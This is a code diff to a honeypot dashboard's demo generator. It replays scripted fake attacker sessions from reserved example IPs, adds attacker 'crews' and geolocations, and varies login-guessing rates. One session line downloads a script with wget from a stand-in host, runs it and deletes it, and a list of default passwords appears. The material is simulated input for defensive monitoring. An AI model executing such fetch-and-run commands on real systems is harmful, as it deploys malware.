@@ -1,7 +1,7 @@
 """Fake attacks for --demo. They go through the project's real collector, rules and defenses into a temporary
 database, so the page reads them exactly like real ones. Only the honeypot and the AI's answers are invented.
 Every IP is from 203.0.113.0/24, a range reserved for examples."""
-import json, os, random, shutil, sys, tempfile, threading, time
+import json, math, os, random, shutil, sys, tempfile, threading, time
 from collections import Counter
 from datetime import datetime, timedelta, timezone
 
@@ -56,6 +56,8 @@ SESSIONS = {
             [(3.0, "wget http://203.0.113.66/a.sh"), (6.5, "sh a.sh"), (8.0, "rm a.sh")], 9.0,
             ai(24.0, "malware_deployment", "high", ["T1105", "T1059.004"], "Downloaded a script, ran it and deleted it.")),
 }
+# Other IPs that run the same scripts, so the page can find crews
+CREWS = {"malware": [42, 58, 71, 93, 117, 160], "steal": [135, 166, 181, 222], "key": [27, 33, 108], "probe": [201, 204, 207, 230, 233], "recon": [152]}
 # Password guessers that never get in: IP, how often they come by, logins they try
 GUESSERS = [("203.0.113.5", 30, ["root/123456", "root/111111", "root/admin123"]),
             ("203.0.113.98", 24, ["postgres/postgres", "test/test", "guest/guest"]),
@@ -74,7 +76,13 @@ PLACES = {"203.0.113.41": ["Amsterdam, Netherlands", 52.4, 4.9], "203.0.113.87":
           "203.0.113.134": ["Seoul, South Korea", 37.6, 127], "203.0.113.12": ["Bucharest, Romania", 44.4, 26.1],
           "203.0.113.5": ["Frankfurt, Germany", 50.1, 8.7], "203.0.113.98": ["Mumbai, India", 19.1, 72.9],
           "203.0.113.61": ["Lagos, Nigeria", 6.5, 3.4], "203.0.113.210": ["Buenos Aires, Argentina", -34.6, -58.4],
-          "203.0.113.176": ["Istanbul, Turkey", 41, 29]}
+          "203.0.113.176": ["Istanbul, Turkey", 41, 29], "203.0.113.42": ["Rotterdam, Netherlands", 51.9, 4.5], "203.0.113.58": ["Warsaw, Poland", 52.2, 21],
+          "203.0.113.71": ["Kyiv, Ukraine", 50.4, 30.5], "203.0.113.93": ["Johannesburg, South Africa", -26.2, 28], "203.0.113.117": ["Mexico City, Mexico", 19.4, -99.1],
+          "203.0.113.160": ["Bogotá, Colombia", 4.7, -74.1], "203.0.113.135": ["Busan, South Korea", 35.2, 129.1], "203.0.113.166": ["Tokyo, Japan", 35.7, 139.7],
+          "203.0.113.181": ["Taipei, Taiwan", 25, 121.5], "203.0.113.222": ["Manila, Philippines", 14.6, 121], "203.0.113.27": ["Da Nang, Vietnam", 16.1, 108.2],
+          "203.0.113.33": ["Bangkok, Thailand", 13.8, 100.5], "203.0.113.108": ["Kuala Lumpur, Malaysia", 3.1, 101.7], "203.0.113.201": ["Dallas, United States", 32.8, -96.8],
+          "203.0.113.204": ["Los Angeles, United States", 34, -118.2], "203.0.113.207": ["London, United Kingdom", 51.5, -.1], "203.0.113.230": ["Paris, France", 48.9, 2.4],
+          "203.0.113.233": ["Madrid, Spain", 40.4, -3.7], "203.0.113.152": ["Santiago, Chile", -33.4, -70.7], "203.0.113.14": ["Cairo, Egypt", 30, 31.2]}
 
 
 class Demo:
@@ -130,9 +138,10 @@ class Demo:
             yield self.log(at + after, ip, sid, "command.input", input=text)
         yield self.log(at + leave if leave else t + .3, ip, sid, "session.closed")
 
-    def session(self, name, at, late=0):
-        """late: they stopped typing that long after the first command."""
-        ip, client, logins, cmds, leave, _ = SESSIONS[name]
+    def session(self, name, at, late=0, ip=None):
+        """late: they stopped typing that long after the first command. ip: someone else running the same script."""
+        first, client, logins, cmds, leave, _ = SESSIONS[name]
+        ip = ip or first
         cmds = [(t + (late if i else 0), c) for i, (t, c) in enumerate(cmds)]
         return self.visit(at, ip, client, logins, cmds, leave + late)
 
@@ -157,11 +166,16 @@ class Demo:
                                     ("recon", 41, 0), ("malware", 52, 0), ("caught", 187, 0), ("broken", 210, 0),
                                     ("malware", 320, 0), ("malware", 331, 0), ("steal", 700, 0), ("old", 1290, 0)]:
             lines += self.session(name, now - minutes * 60, late)
+        for name, ips in CREWS.items():
+            for i, last in enumerate(ips):
+                for _ in range(random.randint(1, 4)):
+                    lines += self.session(name, now - random.uniform(1.5, 23.5) * 3600, ip=f"203.0.113.{last}")
         at = now - 24 * 3600
         while at < now - 45:
             ip, _, logins = random.choices(GUESSERS, [g[1] for g in GUESSERS])[0]
             lines += self.visit(at, ip, "SSH-2.0-Go", random.sample(logins, min(len(logins), random.randint(1, 3))), works=False)
-            at += random.expovariate(1 / 75)
+            hour = (now - at) / 3600  # quieter and busier hours
+            at += random.expovariate(1 / (85 + 45 * math.sin(hour * .9) + 22 * math.sin(hour * 2.3)))
         conn = store.connect()
         store.add_lines(conn, [line for _, line in sorted(lines)])
         conn.execute("CREATE TABLE IF NOT EXISTS triage (session TEXT, model TEXT, result TEXT, seconds REAL, PRIMARY KEY (session, model))")
